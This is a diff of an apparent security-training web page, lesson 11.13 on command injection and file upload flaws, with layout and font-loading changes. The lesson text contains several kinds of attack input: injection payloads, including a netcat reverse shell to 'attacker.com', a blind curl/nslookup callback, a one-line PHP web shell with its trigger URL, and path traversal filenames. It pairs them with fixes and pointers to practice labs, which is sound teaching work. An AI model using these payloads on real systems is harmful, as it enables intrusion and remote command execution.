@@ -32,9 +32,9 @@
 <link rel="apple-touch-icon" href="/icons/apple-touch-icon.png">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<!-- Webfonts load without blocking first paint; the --font-* fallback chains in styles.css carry the page until they arrive (or if they never do). -->
-<link rel="preload" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap" as="style" onload="this.onload=null;this.rel='stylesheet'">
-<noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap"></noscript>
+<!-- Webfonts load without blocking first paint. display=optional: a font that is not ready almost at once is skipped for that page view rather than swapped in mid-read, which moved text (CLS). Cached fonts are used on later pages. -->
+<link rel="preload" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=optional" as="style" onload="this.onload=null;this.rel='stylesheet'">
+<noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=optional"></noscript>
 <link rel="stylesheet" href="/styles.css">
 <script src="/ads.js" defer></script>
 <script type="application/ld+json">
@@ -119,26 +119,40 @@
   </div>
 </header>
 <main id="app" tabindex="-1">
-  <div class="reader-wrap static-reader"><div class="reader-main">
-    <nav class="reader-crumb" aria-label="Breadcrumb"><a href="https://kashsec.com/">KashSec Academy</a> · <a href="https://kashsec.com/lesson/">Learning paths</a> · <a href="https://kashsec.com/lesson/11-web-security/">Path 11 — Web Security &amp; Hacking</a> · Command inj. &amp; uploads</nav>
-    <div class="md" id="content"><article><h1>Command injection &amp; file upload flaws</h1>
+  <div class="reader-wrap static-lesson">
+    <aside class="sidebar" aria-label="Lessons in this path">
+      <div class="sb-head"><span>Path 11: Web Security &amp; Hacking</span></div>
+      <ol class="static-sb-list"><li><a href="/lesson/11-web-security/owasp-top-10.html">11.1 The OWASP Top 10</a></li><li><a href="/lesson/11-web-security/burp-setup.html">11.2 Burp Suite &amp; PortSwigger</a></li><li><a href="/lesson/11-web-security/web-recon.html">11.3 Web recon</a></li><li><a href="/lesson/11-web-security/path-traversal-basics.html">11.4 Path Traversal Basics</a></li><li><a href="/lesson/11-web-security/idor.html">11.5 Broken access &amp; IDOR</a></li><li><a href="/lesson/11-web-security/csrf-attacks.html">11.6 CSRF — Cross-Site Request Forgery</a></li><li><a href="/lesson/11-web-security/clickjacking.html">11.7 Clickjacking</a></li><li><a href="/lesson/11-web-security/xss.html">11.8 Cross-Site Scripting</a></li><li><a href="/lesson/11-web-security/web-security-headers-deep-dive.html">11.9 Web Security Headers: A Deep Dive</a></li><li><a href="/lesson/11-web-security/sqli.html">11.10 SQL Injection</a></li><li><a href="/lesson/11-web-security/business-logic-vulnerabilities.html">11.11 Business Logic Vulnerabilities</a></li><li><a href="/lesson/11-web-security/race-conditions-web.html">11.12 Race Conditions in Web Applications</a></li><li><a href="/lesson/11-web-security/cmd-and-upload.html" aria-current="page">11.13 Command inj. &amp; uploads</a></li><li><a href="/lesson/11-web-security/xxe-injection.html">11.14 XXE — XML External Entity Injection</a></li><li><a href="/lesson/11-web-security/file-inclusion-lfi-rfi.html">11.15 Local &amp; Remote File Inclusion (LFI/RFI)</a></li><li><a href="/lesson/11-web-security/deserialization-attacks.html">11.16 Insecure Deserialization</a></li><li><a href="/lesson/11-web-security/ssrf-and-auth.html">11.17 SSRF &amp; auth attacks</a></li><li><a href="/lesson/11-web-security/api-security-fundamentals.html">11.18 API Security Fundamentals</a></li><li><a href="/lesson/11-web-security/graphql-security-basics.html">11.19 GraphQL Security Basics</a></li><li><a href="/lesson/11-web-security/web-application-firewalls.html">11.20 Web Application Firewalls (WAFs)</a></li><li><a href="/lesson/11-web-security/secure-coding-for-web-devs.html">11.21 Secure Coding for Web Developers</a></li><li><a href="/lesson/11-web-security/web-roadmap.html">11.22 Your 90-day roadmap</a></li><li><a href="/lesson/11-web-security/burp-advanced-lab.html">11.23 Advanced Burp Suite Lab</a></li><li><a href="/lesson/11-web-security/jwt-advanced-lab.html">11.24 Advanced JWT Lab</a></li><li><a href="/lesson/11-web-security/ssrf-jwt-lab.html">11.25 SSRF &amp; JWT Lab</a></li><li><a href="/lesson/11-web-security/xss-practical-lab.html">11.26 XSS Practical Lab</a></li></ol>
+      <p class="static-sb-all"><a href="/lesson/">All paths</a></p>
+    </aside>
+    <div class="reader">
+      <div class="reader-nav-top">
+        <div class="reader-crumb"><a href="/lesson/11-web-security/"><span class="crumb-ico"><svg class="kico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M4 19.5A2.5 2.5 0 0 1 6.5 17H20V3H6.5A2.5 2.5 0 0 0 4 5.5z"/><path d="M6.5 17A2.5 2.5 0 0 0 4 19.5 2.5 2.5 0 0 0 6.5 22H20v-5"/></svg></span>Path 11: Web Security &amp; Hacking</a> &nbsp;·&nbsp; Sub-lesson 11.13 &nbsp;·&nbsp; <time datetime="2026-07-26">Updated Jul 26, 2026</time> &nbsp;·&nbsp; <span class="read-time">⏱ ~8 min read</span></div>
+        <div class="reader-actions" data-static-placeholder aria-hidden="true"><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="complete-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg><span>Mark complete</span></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="btn-ghost sm mobile-only" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24" width="15" height="15"></svg> Lessons</button></div>
+      </div>
+      <div class="lesson-track" aria-hidden="true">
+        <div class="lt-label"><span>Lesson 13 of 26</span><span class="lt-done">0 done</span></div>
+        <div class="lt-bar"><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg is-current"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span></div>
+      </div>
+      
+      <div class="md" id="content"><article><h1>Command injection &amp; file upload flaws</h1><nav class="toc" aria-label="On this page"><details><summary class="toc-title">On this page<span aria-hidden="true">⌄</span></summary><ul><li><a href="#command-injection">Command injection</a></li><li><a href="#file-upload-vulnerabilities">File upload vulnerabilities</a></li><li><a href="#path-traversal-the-upload-feature-s-other-risk">Path traversal — the upload feature's other risk</a></li><li><a href="#where-these-fit-in-the-owasp-top-10">Where these fit in the OWASP Top 10</a></li><li><a href="#lab-portswigger-command-injection-file-upload-labs">🧪 Lab — PortSwigger command injection &amp; file upload labs</a></li></ul></details></nav><script>if(matchMedia("(min-width:901px)").matches)document.currentScript.previousElementSibling.firstElementChild.open=true</script>
 <p>Two more injection-family bugs — both frequently lead to the most severe possible outcome in web security: <strong>full remote code execution (RCE)</strong> on the server itself.</p>
-<h2>Command injection</h2>
+<h2 id="command-injection">Command injection</h2>
 <h3>The core idea</h3>
 <p>Just like SQL injection tricks a database interpreter, <strong>command injection</strong> tricks the operating system's shell interpreter — happening whenever an application passes user input into a system command without proper isolation.</p>
-<pre><code class="language-python"># VULNERABLE — user input concatenated into a shell command:
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">python</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-python"># VULNERABLE — user input concatenated into a shell command:
 import os
 hostname = request.form["hostname"]
 os.system(f"ping -c 4 {hostname}")
-</code></pre>
+</code></pre></div>
 <p>This looks harmless — a "ping this host" feature. But shells understand special characters that chain multiple commands together:</p>
-<pre><code>hostname: example.com; cat /etc/passwd
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">code</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code>hostname: example.com; cat /etc/passwd
 hostname: example.com &amp;&amp; whoami
 hostname: example.com | nc attacker.com 4444 -e /bin/sh
-</code></pre>
+</code></pre></div>
 <p>The resulting shell command becomes:</p>
-<pre><code class="language-bash">ping -c 4 example.com; cat /etc/passwd
-</code></pre>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">terminal</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-bash">ping -c 4 example.com; cat /etc/passwd
+</code></pre></div>
 <p>The <code>;</code> separates two commands — the shell runs <code>ping</code>, <strong>then</strong> runs <code>cat /etc/passwd</code>, printing the entire contents of a sensitive system file, invisible to the developer who only intended to allow pinging a hostname.</p>
 <h3>Shell metacharacters worth recognising</h3>
 <div class="table-scroll" role="region" tabindex="0" aria-label="Scrollable table"><table>
@@ -175,45 +189,45 @@ hostname: example.com | nc attacker.com 4444 -e /bin/sh
 </tbody></table></div>
 <h3>Finding command injection</h3>
 <p>Look for any feature that plausibly shells out to a system tool: ping/traceroute utilities, image conversion, PDF generation, file compression, DNS lookup tools, network diagnostics. Try:</p>
-<pre><code>; whoami
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">code</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code>; whoami
 | whoami
 ` whoami `
 $(whoami)
 &amp; whoami &amp;
-</code></pre>
+</code></pre></div>
 <p>If any variant causes an unexpected delay, error, or leaks unexpected output, you've likely found injectable command execution.</p>
 <h3>Blind command injection</h3>
 <p>Just like blind SQLi, sometimes there's no visible output — but you can still confirm execution using <strong>time delays</strong> or <strong>out-of-band callbacks</strong>:</p>
-<pre><code>; sleep 10
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">code</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code>; sleep 10
 $(sleep 10)
 ; curl http://your-server.com/confirmed
 ; nslookup $(whoami).your-collaborator-domain.com
-</code></pre>
+</code></pre></div>
 <p>Burp's <strong>Collaborator</strong> feature (Professional edition) automates exactly this out-of-band detection pattern — generating unique callback domains and monitoring for any DNS/HTTP interaction, proving execution even with zero visible output.</p>
 <h3>The fix</h3>
 <ul>
 <li><strong>Avoid shelling out entirely</strong> wherever possible — use language-native libraries instead of invoking system commands (e.g., a proper DNS library instead of shelling out to <code>nslookup</code>).</li>
 <li>If a system command is genuinely unavoidable, use APIs that pass arguments as a <strong>list</strong>, never a single interpolated string:</li>
 </ul>
-<pre><code class="language-python"># SAFE — arguments passed as a list, not through a shell:
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">python</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-python"># SAFE — arguments passed as a list, not through a shell:
 import subprocess
 hostname = request.form["hostname"]
 result = subprocess.run(["ping", "-c", "4", hostname], capture_output=True)
-</code></pre>
+</code></pre></div>
 <p>Passing arguments as a list (rather than a single shell-interpreted string) means metacharacters like <code>;</code> and <code>|</code> are treated as <strong>literal characters</strong> in the hostname argument, not as shell syntax — structurally similar to how parameterised queries defeat SQLi.</p>
 <ul>
 <li><strong>Strict allowlisting</strong> of expected input format (e.g., validate the input actually looks like a hostname/IP before using it at all) as an additional layer.</li>
 </ul>
-<h2>File upload vulnerabilities</h2>
+<h2 id="file-upload-vulnerabilities">File upload vulnerabilities</h2>
 <h3>Why upload features are so dangerous</h3>
 <p>Any feature letting users upload files — profile pictures, documents, attachments — is a direct pathway for an attacker to place <strong>their own code</strong> onto your server, if not properly restricted.</p>
 <h3>The classic attack: uploading a web shell</h3>
 <p>If a server accepts file uploads and doesn't properly validate file type, an attacker uploads a script disguised as an image:</p>
-<pre><code class="language-php">&lt;?php system($_GET['cmd']); ?&gt;
-</code></pre>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">php</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-php">&lt;?php system($_GET['cmd']); ?&gt;
+</code></pre></div>
 <p>Saved as <code>shell.php</code> (or disguised as <code>shell.php.jpg</code>, <code>shell.phP</code>, or using other extension tricks to slip past weak filters). If the attacker can then <strong>access that uploaded file directly via URL</strong>, and the server executes PHP files in that directory:</p>
-<pre><code>http://target.com/uploads/shell.php?cmd=whoami
-</code></pre>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">code</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code>http://target.com/uploads/shell.php?cmd=whoami
+</code></pre></div>
 <p>...they now have arbitrary command execution on the server, exactly like command injection — but delivered via file upload rather than a form field.</p>
 <h3>Common (weak) defences and their bypasses</h3>
 <div class="table-scroll" role="region" tabindex="0" aria-label="Scrollable table"><table>
@@ -249,18 +263,18 @@ result = subprocess.run(["ping", "-c", "4", hostname], capture_output=True)
 <li><strong>Set a strict <code>Content-Type</code>/<code>Content-Disposition</code></strong> on serving uploaded files so browsers download rather than execute/render them where inappropriate.</li>
 <li><strong>Virus/malware scanning</strong> on upload as an additional layer for user-generated content platforms.</li>
 </ul>
-<h2>Path traversal — the upload feature's other risk</h2>
+<h2 id="path-traversal-the-upload-feature-s-other-risk">Path traversal — the upload feature's other risk</h2>
 <p>Related to, but distinct from, uploading malicious file <em>content</em>, an insecure upload feature can also fail on the <strong>filename</strong> itself. If the server naively uses an attacker-supplied filename to decide where to save a file, a filename like <code>../../etc/cron.d/malicious</code> (a <strong>path traversal</strong> or "directory traversal" payload, using <code>../</code> to climb out of the intended upload directory) can let an attacker write files to arbitrary locations on the filesystem entirely — including sensitive locations like scheduled-task directories or web-accessible folders outside the intended uploads path. The same <code>../</code> technique also shows up independently of uploads, in any feature that reads a file based on user input (<code>GET /download?file=../../etc/passwd</code>), which is why filename and file-path handling deserves the same never-trust-the-client discipline as every other input in this lesson — validate that the resolved path still sits inside the intended directory before ever touching the filesystem.</p>
-<h2>Where these fit in the OWASP Top 10</h2>
+<h2 id="where-these-fit-in-the-owasp-top-10">Where these fit in the OWASP Top 10</h2>
 <p>Both command injection and unrestricted file upload fall under <strong>A03: Injection</strong> and <strong>A05: Security Misconfiguration</strong> territory from Path 11.1 — different delivery mechanisms, same underlying theme: <strong>untrusted input being interpreted somewhere it shouldn't be trusted.</strong></p>
-<h2>🧪 Lab — PortSwigger command injection &amp; file upload labs</h2>
+<h2 id="lab-portswigger-command-injection-file-upload-labs">🧪 Lab — PortSwigger command injection &amp; file upload labs</h2>
 <ol>
 <li>Work through <a href="https://portswigger.net/web-security/os-command-injection">PortSwigger's OS command injection labs</a> — practise both visible and blind detection techniques.</li>
 <li>Then work through <a href="https://portswigger.net/web-security/file-upload">PortSwigger's File upload vulnerabilities labs</a> — practise the extension/content-type/magic-bytes bypass techniques described above, in a safe, legal, hosted environment.</li>
 </ol>
 <p>These labs let you safely practise techniques that would otherwise require setting up your own deliberately-vulnerable server — exactly the kind of hands-on repetition that builds real skill.</p>
 <p>A file upload feature checks the <code>Content-Type</code> header to ensure only <code>image/jpeg</code> or <code>image/png</code> are accepted. Why is this check, on its own, essentially worthless as a security control?</p>
-<details><summary>Show answer</summary>The <code>Content-Type</code> header is set entirely by the <strong>client</strong> (the browser or, more relevantly, an attacker using a proxy like Burp) and can be changed to any arbitrary value regardless of the file's actual content. An attacker simply intercepts the upload request and sets <code>Content-Type: image/jpeg</code> while the file body itself remains a fully functional malicious script — the header claims one thing while the bytes are something else entirely.</details><h2>Key terms</h2>
+<details><summary>Show answer</summary>The <code>Content-Type</code> header is set entirely by the <strong>client</strong> (the browser or, more relevantly, an attacker using a proxy like Burp) and can be changed to any arbitrary value regardless of the file's actual content. An attacker simply intercepts the upload request and sets <code>Content-Type: image/jpeg</code> while the file body itself remains a fully functional malicious script — the header claims one thing while the bytes are something else entirely.</details><h2 id="key-terms">Key terms</h2>
 <ul>
 <li><strong>Command injection</strong> — attacker input executed as an OS shell command.</li>
 <li><strong>Shell metacharacters</strong> — <code>;</code>, <code>&amp;&amp;</code>, <code>\|</code>, <code>`</code>, <code>$()</code> — used to chain or substitute commands.</li>
@@ -268,7 +282,7 @@ result = subprocess.run(["ping", "-c", "4", hostname], capture_output=True)
 <li><strong>Web shell</strong> — a malicious script uploaded to gain remote command execution via file upload.</li>
 <li><strong>Magic bytes</strong> — the file-type-identifying bytes at the start of a file, sometimes spoofed.</li>
 </ul>
-<h2>Recap</h2>
+<h2 id="recap">Recap</h2>
 <ul>
 <li>Command injection tricks the OS shell into running attacker commands via unsanitised input passed to system calls.</li>
 <li>Pass command arguments as lists, never interpolated shell strings, to structurally prevent injection.</li>
@@ -285,7 +299,8 @@ result = subprocess.run(["ping", "-c", "4", hostname], capture_output=True)
 </ul>
 <p><strong>Next up →</strong> <a href="/lesson/11-web-security/xxe-injection.html">XXE — XML External Entity Injection</a></p>
 <nav class="pager"><a href="/lesson/11-web-security/race-conditions-web.html">← Race Conditions in Web Applications</a><a href="/lesson/11-web-security/xxe-injection.html">XXE — XML External Entity Injection →</a></nav></article></div>
-  </div></div>
+    </div>
+  </div>
 </main>
 <footer class="footer">
   <div class="foot-top">
